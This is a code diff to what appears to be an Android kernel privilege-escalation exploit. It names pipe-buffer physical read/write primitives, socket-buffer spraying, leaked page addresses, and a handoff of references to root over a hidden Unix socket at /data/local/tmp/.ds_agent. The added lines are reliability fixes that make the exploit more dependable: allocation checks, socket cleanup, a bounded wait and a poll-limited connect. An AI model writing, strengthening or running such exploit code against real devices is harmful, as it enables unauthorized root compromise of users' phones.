@@ -1,4 +1,5 @@
 #include "common.h"
+#include <poll.h>
 
 #if defined(PHYS_P0_ORACLE) && PHYS_P0_ORACLE
 #include P0_FINGERPRINT_HEADER
@@ -176,6 +177,10 @@ uintptr_t prepare_pipe_buffer_page_child(void) {
   }
 
   unsigned char *buf = malloc(SKB_SEND_SIZE);
+  if (buf == NULL) {
+    pr_error("pipe skb buffer alloc failed\n");
+    return 0;
+  }
   memset(buf, 0x50, SKB_SEND_SIZE);
 
   int skb_sv[2];
@@ -235,6 +240,8 @@ uintptr_t prepare_pipe_buffer_page_child(void) {
     free_ctx_storage(&pre);
     free_ctx_storage(&post);
     free(buf);
+    SYSCHK(close(skb_sv[0]));
+    SYSCHK(close(skb_sv[1]));
     return 0;
   }
   uintptr_t base = leaked & ~(ORDER3_SIZE - 1);
@@ -724,7 +731,14 @@ int install_pipe_physrw(int fd) {
   if (pipebuf_page_base == 0) {
     atomic_store(&pipe_prepare_done, 0);
     atomic_store(&pipe_prepare_request, 1);
-    while (!atomic_load(&pipe_prepare_done)) {
+    /* Bound the wait: if the prepare worker dies without setting the flag,
+       this loop would otherwise spin forever. 120000 * 10ms = 1200s, matching
+       the exploit's P0 attempt timeout. */
+    for (int spins = 0; !atomic_load(&pipe_prepare_done); spins++) {
+      if (spins >= 120000) {
+        pr_error("pipe prepare timeout waiting for worker\n");
+        return 0;
+      }
       usleep(10000);
     }
   }
@@ -930,10 +944,30 @@ static int transfer_p0_references_to_root(int retained_pipe_index) {
   address.sun_family = AF_UNIX;
   snprintf(address.sun_path, sizeof(address.sun_path), "%s",
            "/data/local/tmp/.ds_agent");
-  if (connect(socket_fd, (struct sockaddr *)&address, sizeof(address)) != 0) {
+  /* SO_RCVTIMEO/SO_SNDTIMEO do not bound connect(); a daemon that never
+   * accepts would otherwise hang here past the keeper deadline. Use a
+   * non-blocking connect bounded by poll, then restore blocking mode. */
+  int flags = fcntl(socket_fd, F_GETFL, 0);
+  fcntl(socket_fd, F_SETFL, flags | O_NONBLOCK);
+  if (connect(socket_fd, (struct sockaddr *)&address, sizeof(address)) != 0 &&
+      errno != EINPROGRESS) {
     close(socket_fd);
     return 0;
   }
+  struct pollfd connect_poll = {.fd = socket_fd, .events = POLLOUT};
+  if (poll(&connect_poll, 1, 3000) <= 0) {
+    close(socket_fd);
+    return 0;
+  }
+  int connect_err = 0;
+  socklen_t connect_err_len = sizeof(connect_err);
+  if (getsockopt(socket_fd, SOL_SOCKET, SO_ERROR, &connect_err,
+                 &connect_err_len) != 0 ||
+      connect_err != 0) {
+    close(socket_fd);
+    return 0;
+  }
+  fcntl(socket_fd, F_SETFL, flags);
 
   char allowed = 0;
   char operation = 'H';
